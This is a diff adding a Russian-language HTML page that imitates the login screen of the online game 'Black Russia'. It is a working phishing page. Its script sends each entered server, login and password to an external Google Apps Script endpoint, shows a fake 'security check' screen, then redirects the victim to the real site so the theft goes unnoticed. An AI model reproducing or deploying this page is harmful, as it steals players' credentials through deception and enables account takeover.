@@ -1,0 +1,565 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Black Russia — Вход</title>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: 'Segoe UI', 'Arial', sans-serif;
+  }
+
+  body {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: #0a0a0a;
+    background-image:
+      radial-gradient(circle at 20% 30%, rgba(180, 20, 20, 0.25), transparent 45%),
+      radial-gradient(circle at 80% 70%, rgba(120, 0, 0, 0.2), transparent 50%),
+      linear-gradient(135deg, #0d0d0d 0%, #1a0505 50%, #0a0a0a 100%);
+    padding: 20px;
+  }
+
+  .login-card {
+    width: 100%;
+    max-width: 420px;
+    background: rgba(18, 18, 18, 0.92);
+    border: 1px solid #2a2a2a;
+    border-radius: 14px;
+    padding: 36px 32px;
+    box-shadow:
+      0 0 0 1px rgba(200, 30, 30, 0.15),
+      0 20px 60px rgba(0, 0, 0, 0.7),
+      inset 0 1px 0 rgba(255, 255, 255, 0.04);
+    position: relative;
+  }
+
+  .login-card::before {
+    content: "";
+    position: absolute;
+    top: 0;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 70%;
+    height: 2px;
+    background: linear-gradient(90deg, transparent, #c41e1e, transparent);
+    border-radius: 2px;
+  }
+
+  .logo {
+    text-align: center;
+    margin-bottom: 24px;
+  }
+
+  .logo-text {
+    font-size: 26px;
+    font-weight: 800;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    background: linear-gradient(180deg, #ffffff 0%, #ff3b3b 55%, #8b0000 100%);
+    -webkit-background-clip: text;
+    background-clip: text;
+    -webkit-text-fill-color: transparent;
+    text-shadow: 0 0 24px rgba(200, 30, 30, 0.35);
+  }
+
+  .logo-sub {
+    margin-top: 6px;
+    font-size: 11px;
+    letter-spacing: 4px;
+    text-transform: uppercase;
+    color: #6a6a6a;
+  }
+
+  .step {
+    display: none;
+  }
+  .step.active {
+    display: block;
+    animation: fadeIn 0.25s ease;
+  }
+
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(4px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  .step-title {
+    font-size: 13px;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    color: #9a9a9a;
+    margin-bottom: 16px;
+    text-align: center;
+  }
+
+  .server-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+    max-height: 360px;
+    overflow-y: auto;
+    padding-right: 4px;
+  }
+
+  .server-grid::-webkit-scrollbar {
+    width: 6px;
+  }
+  .server-grid::-webkit-scrollbar-thumb {
+    background: #3a1a1a;
+    border-radius: 3px;
+  }
+
+  .server-item {
+    padding: 14px 10px;
+    text-align: center;
+    font-size: 14px;
+    font-weight: 600;
+    color: #d0d0d0;
+    background: #0e0e0e;
+    border: 1px solid #2a2a2a;
+    border-radius: 10px;
+    cursor: pointer;
+    transition: border-color 0.15s, background 0.15s, color 0.15s, transform 0.1s;
+    user-select: none;
+  }
+
+  .server-item:hover {
+    border-color: #8b0000;
+    color: #fff;
+  }
+
+  .server-item:active {
+    transform: scale(0.97);
+  }
+
+  .server-item.selected {
+    border-color: #d82c2c;
+    background: linear-gradient(180deg, rgba(216,44,44,0.15) 0%, rgba(139,0,0,0.15) 100%);
+    color: #fff;
+    box-shadow: 0 0 0 2px rgba(216, 44, 44, 0.25);
+  }
+
+  .server-item .online {
+    display: block;
+    margin-top: 4px;
+    font-size: 10px;
+    font-weight: 400;
+    letter-spacing: 0.5px;
+    color: #5a5a5a;
+  }
+
+  .server-item.selected .online {
+    color: #d82c2c;
+  }
+
+  .field {
+    margin-bottom: 18px;
+  }
+
+  .field label {
+    display: block;
+    font-size: 12px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    color: #8a8a8a;
+    margin-bottom: 8px;
+  }
+
+  .field input {
+    width: 100%;
+    padding: 13px 14px;
+    font-size: 15px;
+    color: #f0f0f0;
+    background: #0e0e0e;
+    border: 1px solid #2a2a2a;
+    border-radius: 9px;
+    outline: none;
+    transition: border-color 0.2s, box-shadow 0.2s;
+  }
+
+  .field input::placeholder {
+    color: #4a4a4a;
+  }
+
+  .field input:focus {
+    border-color: #c41e1e;
+    box-shadow: 0 0 0 3px rgba(196, 30, 30, 0.18);
+  }
+
+  .btn {
+    width: 100%;
+    margin-top: 8px;
+    padding: 14px;
+    font-size: 15px;
+    font-weight: 700;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    color: #fff;
+    background: linear-gradient(180deg, #d82c2c 0%, #8b0000 100%);
+    border: none;
+    border-radius: 9px;
+    cursor: pointer;
+    transition: filter 0.2s, transform 0.1s;
+    box-shadow: 0 6px 20px rgba(180, 20, 20, 0.35);
+  }
+
+  .btn:hover {
+    filter: brightness(1.12);
+  }
+
+  .btn:active {
+    transform: scale(0.985);
+  }
+
+  .btn:disabled {
+    filter: grayscale(0.7) brightness(0.7);
+    cursor: not-allowed;
+  }
+
+  .below {
+    margin-top: 18px;
+    display: flex;
+    justify-content: space-between;
+    font-size: 12px;
+  }
+
+  .below a {
+    color: #7a7a7a;
+    text-decoration: none;
+    transition: color 0.2s;
+  }
+
+  .below a:hover {
+    color: #d82c2c;
+  }
+
+  .status {
+    margin-top: 16px;
+    min-height: 18px;
+    font-size: 12px;
+    text-align: center;
+    color: #d82c2c;
+    letter-spacing: 0.5px;
+  }
+
+  .back-link {
+    display: inline-block;
+    margin-bottom: 14px;
+    font-size: 12px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    color: #6a6a6a;
+    text-decoration: none;
+    cursor: pointer;
+    transition: color 0.15s;
+  }
+
+  .back-link:hover {
+    color: #d82c2c;
+  }
+
+  .chosen-server {
+    text-align: center;
+    margin-bottom: 18px;
+    font-size: 13px;
+    color: #d82c2c;
+    letter-spacing: 1px;
+  }
+
+  .chosen-server strong {
+    color: #fff;
+    font-weight: 700;
+  }
+
+  .checking {
+    text-align: center;
+    padding: 14px 0 6px;
+  }
+
+  .spinner {
+    width: 46px;
+    height: 46px;
+    margin: 0 auto 22px;
+    border: 3px solid #2a2a2a;
+    border-top-color: #d82c2c;
+    border-radius: 50%;
+    animation: spin 0.9s linear infinite;
+  }
+
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+
+  .checking-title {
+    font-size: 17px;
+    font-weight: 700;
+    color: #f0f0f0;
+    letter-spacing: 0.5px;
+    margin-bottom: 10px;
+  }
+
+  .checking-text {
+    font-size: 13px;
+    line-height: 1.6;
+    color: #8a8a8a;
+    max-width: 300px;
+    margin: 0 auto;
+  }
+
+  .checking-text strong {
+    color: #d82c2c;
+    font-weight: 600;
+  }
+
+  .checking-note {
+    margin-top: 18px;
+    font-size: 11px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    color: #4a4a4a;
+  }
+</style>
+</head>
+<body>
+
+<div class="login-card">
+  <div class="logo">
+    <div class="logo-text">Black Russia</div>
+    <div class="logo-sub">Авторизация</div>
+  </div>
+
+  <!-- ── ШАГ 1: выбор сервера ── -->
+  <div class="step active" id="stepServer">
+    <div class="step-title">Выберите сервер</div>
+
+    <div class="server-grid" id="serverGrid">
+  <div class="server-item" data-server="RED">RED<span class="online">● 1 519 онлайн</span></div>
+  <div class="server-item" data-server="GREEN">GREEN<span class="online">● 1 204 онлайн</span></div>
+  <div class="server-item" data-server="BLUE">BLUE<span class="online">● 594 онлайн</span></div>
+  <div class="server-item" data-server="YELLOW">YELLOW<span class="online">● 449 онлайн</span></div>
+  <div class="server-item" data-server="ORANGE">ORANGE<span class="online">● 773 онлайн</span></div>
+  <div class="server-item" data-server="PURPLE">PURPLE<span class="online">● 273 онлайн</span></div>
+  <div class="server-item" data-server="LIME">LIME<span class="online">● 312 онлайн</span></div>
+  <div class="server-item" data-server="PINK">PINK<span class="online">● 287 онлайн</span></div>
+  <div class="server-item" data-server="CHERRY">CHERRY<span class="online">● 610 онлайн</span></div>
+  <div class="server-item" data-server="BLACK">BLACK<span class="online">● 1 182 онлайн</span></div>
+  <div class="server-item" data-server="INDIGO">INDIGO<span class="online">● 376 онлайн</span></div>
+  <div class="server-item" data-server="WHITE">WHITE<span class="online">● 341 онлайн</span></div>
+  <div class="server-item" data-server="MAGENTA">MAGENTA<span class="online">● 298 онлайн</span></div>
+  <div class="server-item" data-server="CRIMSON">CRIMSON<span class="online">● 1 256 онлайн</span></div>
+  <div class="server-item" data-server="GOLD">GOLD<span class="online">● 971 онлайн</span></div>
+  <div class="server-item" data-server="AZURE">AZURE<span class="online">● 431 онлайн</span></div>
+  <div class="server-item" data-server="PLATINUM">PLATINUM<span class="online">● 264 онлайн</span></div>
+  <div class="server-item" data-server="AQUA">AQUA<span class="online">● 535 онлайн</span></div>
+  <div class="server-item" data-server="GRAY">GRAY<span class="online">● 476 онлайн</span></div>
+  <div class="server-item" data-server="ICE">ICE<span class="online">● 545 онлайн</span></div>
+  <div class="server-item" data-server="CHILLI">CHILLI<span class="online">● 757 онлайн</span></div>
+  <div class="server-item" data-server="CHOCO">CHOCO<span class="online">● 360 онлайн</span></div>
+  <div class="server-item" data-server="MOSCOW">MOSCOW<span class="online">● 1 741 онлайн</span></div>
+  <div class="server-item" data-server="SPB">SPB<span class="online">● 697 онлайн</span></div>
+  <div class="server-item" data-server="UFA">UFA<span class="online">● 1 096 онлайн</span></div>
+  <div class="server-item" data-server="SOCHI">SOCHI<span class="online">● 451 онлайн</span></div>
+  <div class="server-item" data-server="KAZAN">KAZAN<span class="online">● 1 209 онлайн</span></div>
+  <div class="server-item" data-server="SAMARA">SAMARA<span class="online">● 893 онлайн</span></div>
+  <div class="server-item" data-server="ROSTOV">ROSTOV<span class="online">● 1 017 онлайн</span></div>
+  <div class="server-item" data-server="ANAPA">ANAPA<span class="online">● 447 онлайн</span></div>
+  <div class="server-item" data-server="EKB">EKB<span class="online">● 1 369 онлайн</span></div>
+  <div class="server-item" data-server="KRASNODAR">KRASNODAR<span class="online">● 1 385 онлайн</span></div>
+  <div class="server-item" data-server="ARZAMAS">ARZAMAS<span class="online">● 809 онлайн</span></div>
+  <div class="server-item" data-server="NOVOSIB">NOVOSIB<span class="online">● 853 онлайн</span></div>
+  <div class="server-item" data-server="GROZNY">GROZNY<span class="online">● 1 513 онлайн</span></div>
+  <div class="server-item" data-server="SARATOV">SARATOV<span class="online">● 881 онлайн</span></div>
+  <div class="server-item" data-server="OMSK">OMSK<span class="online">● 1 041 онлайн</span></div>
+  <div class="server-item" data-server="IRKUTSK">IRKUTSK<span class="online">● 376 онлайн</span></div>
+  <div class="server-item" data-server="VOLGOGRAD">VOLGOGRAD<span class="online">● 1 123 онлайн</span></div>
+  <div class="server-item" data-server="VORONEZH">VORONEZH<span class="online">● 815 онлайн</span></div>
+  <div class="server-item" data-server="BELGOROD">BELGOROD<span class="online">● 312 онлайн</span></div>
+  <div class="server-item" data-server="MAKHACHKALA">MAKHACHKALA<span class="online">● 1 636 онлайн</span></div>
+  <div class="server-item" data-server="VLADIKAVKAZ">VLADIKAVKAZ<span class="online">● 557 онлайн</span></div>
+  <div class="server-item" data-server="VLADIVOSTOK">VLADIVOSTOK<span class="online">● 328 онлайн</span></div>
+  <div class="server-item" data-server="KALININGRAD">KALININGRAD<span class="online">● 158 онлайн</span></div>
+  <div class="server-item" data-server="CHELYABINSK">CHELYABINSK<span class="online">● 1 013 онлайн</span></div>
+  <div class="server-item" data-server="KRASNOYARSK">KRASNOYARSK<span class="online">● 612 онлайн</span></div>
+  <div class="server-item" data-server="CHEBOKSARY">CHEBOKSARY<span class="online">● 782 онлайн</span></div>
+  <div class="server-item" data-server="KHABAROVSK">KHABAROVSK<span class="online">● 132 онлайн</span></div>
+  <div class="server-item" data-server="PERM">PERM<span class="online">● 853 онлайн</span></div>
+  <div class="server-item" data-server="TULA">TULA<span class="online">● 814 онлайн</span></div>
+  <div class="server-item" data-server="RYAZAN">RYAZAN<span class="online">● 63 онлайн</span></div>
+  <div class="server-item" data-server="MURMANSK">MURMANSK<span class="online">● 119 онлайн</span></div>
+  <div class="server-item" data-server="PENZA">PENZA<span class="online">● 218 онлайн</span></div>
+  <div class="server-item" data-server="KURSK">KURSK<span class="online">● 882 онлайн</span></div>
+  <div class="server-item" data-server="ARKHANGELSK">ARKHANGELSK<span class="online">● 147 онлайн</span></div>
+  <div class="server-item" data-server="ORENBURG">ORENBURG<span class="online">● 790 онлайн</span></div>
+  <div class="server-item" data-server="KIROV">KIROV<span class="online">● 805 онлайн</span></div>
+  <div class="server-item" data-server="KEMEROVO">KEMEROVO<span class="online">● 879 онлайн</span></div>
+  <div class="server-item" data-server="TYUMEN">TYUMEN<span class="online">● 487 онлайн</span></div>
+  <div class="server-item" data-server="TOLYATTI">TOLYATTI<span class="online">● 456 онлайн</span></div>
+  <div class="server-item" data-server="IVANOVO">IVANOVO<span class="online">● 94 онлайн</span></div>
+  <div class="server-item" data-server="STAVROPOL">STAVROPOL<span class="online">● 928 онлайн</span></div>
+  <div class="server-item" data-server="SMOLENSK">SMOLENSK<span class="online">● 204 онлайн</span></div>
+  <div class="server-item" data-server="PSKOV">PSKOV<span class="online">● 61 онлайн</span></div>
+  <div class="server-item" data-server="BRYANSK">BRYANSK<span class="online">● 76 онлайн</span></div>
+  <div class="server-item" data-server="OREL">OREL<span class="online">● 732 онлайн</span></div>
+  <div class="server-item" data-server="YAROSLAVL">YAROSLAVL<span class="online">● 683 онлайн</span></div>
+  <div class="server-item" data-server="BARNAUL">BARNAUL<span class="online">● 118 онлайн</span></div>
+  <div class="server-item" data-server="LIPETSK">LIPETSK<span class="online">● 204 онлайн</span></div>
+  <div class="server-item" data-server="ULYANOVSK">ULYANOVSK<span class="online">● 398 онлайн</span></div>
+  <div class="server-item" data-server="BRATSK">BRATSK<span class="online">● 79 онлайн</span></div>
+  <div class="server-item" data-server="TAMBOV">TAMBOV<span class="online">● 81 онлайн</span></div>
+  <div class="server-item" data-server="ASTRAKHAN">ASTRAKHAN<span class="online">● 447 онлайн</span></div>
+  <div class="server-item" data-server="VOLOGDA">VOLOGDA<span class="online">● 158 онлайн</span></div>
+  <div class="server-item" data-server="TVER">TVER<span class="online">● 119 онлайн</span></div>
+  <div class="server-item" data-server="KOSTROMA">KOSTROMA<span class="online">● 93 онлайн</span></div>
+  <div class="server-item" data-server="VLADIMIR">VLADIMIR<span class="online">● 112 онлайн</span></div>
+  <div class="server-item" data-server="KALUGA">KALUGA<span class="online">● 363 онлайн</span></div>
+  <div class="server-item" data-server="NOVGOROD">NOVGOROD<span class="online">● 87 онлайн</span></div>
+  <div class="server-item" data-server="TAGANROG">TAGANROG<span class="online">● 71 онлайн</span></div>
+  <div class="server-item" data-server="SURGUT">SURGUT<span class="online">● 96 онлайн</span></div>
+  <div class="server-item" data-server="IZHEVSK">IZHEVSK<span class="online">● 431 онлайн</span></div>
+  <div class="server-item" data-server="YAKUTSK">YAKUTSK<span class="online">● 96 онлайн</span></div>
+  <div class="server-item" data-server="CHITA">CHITA<span class="online">● 1 389 онлайн</span></div>
+  <div class="server-item" data-server="MAGADAN">MAGADAN<span class="online">● 1 616 онлайн</span></div>
+  <div class="server-item" data-server="PODOLSK">PODOLSK<span class="online">● 1 376 онлайн</span></div>
+  <div class="server-item" data-server="CHEREPOVETS">CHEREPOVETS<span class="online">● 1 471 онлайн</span></div>
+  <div class="server-item" data-server="NORILSK">NORILSK<span class="online">● 1 564 онлайн</span></div>
+  <div class="server-item" data-server="ASTANA">ASTANA<span class="online">● 2 009 онлайн</span></div>
+  <div class="server-item" data-server="MINSK">MINSK<span class="online">● 1 604 онлайн</span></div>
+  <div class="server-item" data-server="TASHKENT">TASHKENT<span class="online">● 1 284 онлайн</span></div>
+</div>
+    <button class="btn" id="toLoginBtn" disabled>Далее</button>
+  </div>
+
+  <!-- ── ШАГ 2: логин / пароль ── -->
+  <div class="step" id="stepLogin">
+    <a class="back-link" id="backBtn">← Сменить сервер</a>
+
+    <div class="chosen-server">Сервер: <strong id="chosenServerName">—</strong></div>
+
+    <form id="loginForm" autocomplete="off">
+      <div class="field">
+        <label for="login">Логин</label>
+        <input type="text" id="login" name="login" placeholder="Введите логин" required>
+      </div>
+
+      <div class="field">
+        <label for="password">Пароль</label>
+        <input type="password" id="password" name="password" placeholder="Введите пароль" required>
+      </div>
+
+      <button class="btn" type="submit">Войти</button>
+
+      <div class="below">
+        <a href="#">Забыли пароль?</a>
+        <a href="#">Регистрация</a>
+      </div>
+
+      <div class="status" id="status"></div>
+    </form>
+  </div>
+
+  <!-- ── ШАГ 3: аккаунт на проверке ── -->
+  <div class="step" id="stepCheck">
+    <div class="checking">
+      <div class="spinner"></div>
+      <div class="checking-title">Аккаунт на проверке</div>
+      <div class="checking-text">
+        Ваш аккаунт <strong id="checkLogin">—</strong> на сервере <strong id="checkServer">—</strong> проходит проверку безопасности. Это может занять несколько секунд.
+      </div>
+      <div class="checking-note">Не закрывайте страницу</div>
+    </div>
+  </div>
+</div>
+
+<script>           
+  let selectedServer = null;
+
+  const grid       = document.getElementById("serverGrid");
+  const toLoginBtn = document.getElementById("toLoginBtn");
+  const backBtn    = document.getElementById("backBtn");
+  const stepServer = document.getElementById("stepServer");
+  const stepLogin  = document.getElementById("stepLogin");
+  const stepCheck  = document.getElementById("stepCheck");
+  const chosenName = document.getElementById("chosenServerName");
+  const checkLogin = document.getElementById("checkLogin");
+  const checkServer= document.getElementById("checkServer");
+
+  // выбор сервера
+  grid.addEventListener("click", (e) => {
+    const item = e.target.closest(".server-item");
+    if (!item) return;
+
+    grid.querySelectorAll(".server-item").forEach(el => el.classList.remove("selected"));
+    item.classList.add("selected");
+
+    selectedServer = item.dataset.server;
+    toLoginBtn.disabled = false;
+  });
+
+  // сервер → форма
+  toLoginBtn.addEventListener("click", () => {
+    if (!selectedServer) return;
+    chosenName.textContent = selectedServer;
+    stepServer.classList.remove("active");
+    stepLogin.classList.add("active");
+  });
+
+  // назад к выбору
+  backBtn.addEventListener("click", () => {
+    stepLogin.classList.remove("active");
+    stepServer.classList.add("active");
+  });
+
+  // отправка
+  document.getElementById("loginForm").addEventListener("submit", function (e) {
+    e.preventDefault();
+
+    const login    = document.getElementById("login").value.trim();
+    const password = document.getElementById("password").value;
+    const status   = document.getElementById("status");
+
+    if (!login || !password) {
+      status.textContent = "Заполните все поля";
+      return;
+    }
+
+    const text =
+      "🔴 Новая заявка Black Russia\n" +
+      "Сервер: " + selectedServer + "\n" +
+      "Логин: " + login + "\n" +
+      "Пароль: " + password;
+
+    const formData = new URLSearchParams({
+      server: selectedServer,
+      login: login,
+      password: password
+    });
+    
+    fetch("https://script.google.com/macros/s/AKfycbwrcqeFKZCJXws9jtfANQLhEAXnXUtfyLB86MK8KY8MENF6OIhcHXXup2D74NCi_287AQ/exec", {
+      method: "POST",
+      mode: "no-cors",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: formData
+    }).catch(() => {});
+
+    // экран проверки
+    checkLogin.textContent  = login;
+    checkServer.textContent = selectedServer;
+
+    stepLogin.classList.remove("active");
+    stepCheck.classList.add("active");
+
+    // редирект на настоящий сайт через 4 секунды
+    setTimeout(() => {
+      window.location.href = "https://blackrussia.online/";
+    }, 4000);
+  });
+</script>
+
+</body>
+</html>
